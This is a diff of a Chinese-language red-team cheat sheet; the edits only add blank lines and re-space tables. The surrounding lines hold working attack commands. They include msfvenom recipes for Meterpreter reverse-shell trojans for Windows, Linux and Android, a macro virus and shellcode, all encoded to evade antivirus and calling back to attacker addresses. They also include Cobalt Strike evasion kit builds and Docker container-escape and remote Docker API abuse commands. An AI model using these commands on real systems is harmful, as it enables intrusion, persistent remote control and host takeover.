@@ -28,31 +28,37 @@ exploit / run          # 攻击
 ### 生成木马（msfvenom）
 
 **Windows 单次编码：**
+
 ```bash
 msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.10.10 LPORT=443 -b "\x00" -e x86/shikata_ga_nai -i 10 -f exe -o ./vip.exe
 ```
 
 **Windows 多次编码：**
+
 ```bash
 msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.10.10 LPORT=443 -b "\x00" -e x86/shikata_ga_nai -i 20 | msfvenom -a x86 --platform windows -e x86/alphaupper -i 10 -f exe -o ./vip.exe
 ```
 
 **以程序为模板生成：**
+
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=1.1.1.1 LPORT=443 -f exe -o ./vip.exe -k -x demo.exe
 ```
 
 **Linux 单次编码：**
+
 ```bash
 msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST=1.1.1.1 LPORT=443 -e x64/xor -i 10 -f elf -o ./payload
 ```
 
 **宏病毒木马：**
+
 ```bash
 msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.10.10 LPORT=443 -b "\x00" -e x86/shikata_ga_nai -i 10 -f vba-exe
 ```
 
 **Shellcode：**
+
 ```bash
 # C 格式
 msfvenom -p windows/x64/meterpreter/reverse_tcp -e x64/shikata_ga_nai -i 10 -f c -o payload.c LHOST=1.1.1.1 LPORT=443
@@ -65,6 +71,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp -f raw -o shell.raw LHOST=1.1.1.
 ```
 
 **Android 木马：**
+
 ```bash
 msfvenom -p android/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=443 R > ./hack.apk
 ```
@@ -72,7 +79,7 @@ msfvenom -p android/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=443 R > ./hack.
 **msfvenom 参数详解：**
 
 | 参数 | 说明 |
-| ------|------|
+| ------ | ------ |
 | `-a` | 指定系统位数（x86/x64） |
 | `--platform` | 指定操作系统 |
 | `-p` | 指定 payload |
@@ -156,6 +163,7 @@ portscan 127.0.0.1          # 端口扫描
 ### CS & MSF 联动
 
 **CS → MSF：**
+
 ```bash
 # MSF 操作
 use exploit/multi/handler
@@ -169,6 +177,7 @@ run
 ```
 
 **MSF → CS：**
+
 ```bash
 # CS 操作：建立 HTTP 监听器
 
@@ -306,7 +315,7 @@ hijackHTTPRequest = func(isHttps, url, req, forward, drop) {
 ### 主域名收集
 
 | 工具 | URL |
-| ------|-----|
+| ------ | ----- |
 | 站长之家备案查询 | <https://icp.chinaz.com/> |
 | 站长之家 whois | <https://whois.chinaz.com/> |
 | 同注册者域名查询 | <https://website.informer.com/> |
@@ -521,6 +530,7 @@ sudo systemctl start docker && sudo systemctl enable docker
 ```
 
 **常用命令：**
+
 ```bash
 docker pull ubuntu:22.04                      # 拉取镜像
 docker image ls                               # 列出镜像
@@ -533,6 +543,7 @@ docker exec -it <container> /bin/bash         # 进入容器
 ```
 
 **Dockerfile 语法：**
+
 ```dockerfile
 FROM ubuntu                          # 基础镜像
 RUN apt update && apt install nginx  # 运行命令
@@ -543,6 +554,7 @@ EXPOSE 80                            # 暴露端口
 ```
 
 **Docker Compose：**
+
 ```yaml
 version: '3.3'
 services:
@@ -571,6 +583,7 @@ networks:
 - 不同 Docker 版本的逃逸漏洞
 
 **特权容器逃逸：**
+
 ```bash
 capsh --print                          # 列出特权 Docker 的功能
 mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
@@ -584,6 +597,7 @@ sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"
 ```
 
 **通过暴露的 Docker 守护程序逃逸：**
+
 ```bash
 groups                                              # 查看是否在 docker 组
 find / -name docker.sock                            # 寻找 Docker 套接字
@@ -591,6 +605,7 @@ docker run -v /:/mnt --rm -it alpine chroot /mnt sh # 挂载宿主机
 ```
 
 **远程 Docker API 利用：**
+
 ```bash
 nmap -sV -p 2375 <target>                    # 扫描 Docker API
 curl http://target:2375/version              # 确认
@@ -598,6 +613,7 @@ docker -H tcp://target:2375 ps               # 远程执行 Docker 命令
 ```
 
 **滥用命名空间逃逸：**
+
 ```bash
 nsenter --target 1 --mount --uts --ipc --net /bin/bash
 # --target 1: PID 1 的命名空间（宿主机 init）
@@ -619,6 +635,7 @@ nsenter --target 1 --mount --uts --ipc --net /bin/bash
 ### Artifact Kit
 
 用于自定义 Beacon payload 的生成方式：
+
 ```bash
 # 构建自定义 artifact
 cd arsenal-kit/kits/artifact
@@ -628,6 +645,7 @@ cd arsenal-kit/kits/artifact
 ### Sleep Mask Kit
 
 自定义 Beacon 内存混淆：
+
 ```bash
 cd arsenal-kit/kits/sleepmask
 sudo ./build.sh /tmp/sleepmask
@@ -684,6 +702,7 @@ post-ex {
 ### Python 渗透测试脚本
 
 **子域名扫描：**
+
 ```python
 import requests, concurrent.futures, argparse
 
@@ -700,6 +719,7 @@ def subdomain_enum(domain, word_list, thread):
 ```
 
 **目录扫描：**
+
 ```python
 def dir_enum(url, prefix, dir_str, suffix):
     r = requests.get(f"{url}/{prefix}{dir_str}{suffix}")
@@ -708,6 +728,7 @@ def dir_enum(url, prefix, dir_str, suffix):
 ```
 
 **端口扫描：**
+
 ```python
 import socket
 def probe_port(ip, port):
@@ -717,6 +738,7 @@ def probe_port(ip, port):
 ```
 
 **ARP 网络扫描：**
+
 ```python
 from scapy.all import Ether, ARP, srp
 packet = Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip_range)
